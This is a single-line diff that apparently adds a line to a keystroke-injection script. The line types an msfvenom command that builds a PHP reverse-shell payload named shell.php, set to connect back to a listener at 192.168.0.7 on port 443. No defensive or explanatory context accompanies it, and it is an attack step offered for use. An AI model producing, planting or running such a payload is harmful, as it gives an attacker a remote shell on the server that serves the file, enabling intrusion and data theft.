@@ -1,0 +1,1 @@
+STRING msfvenom -p php/reverse_php LHOST=192.168.0.7 LPORT=443 -o shell.php
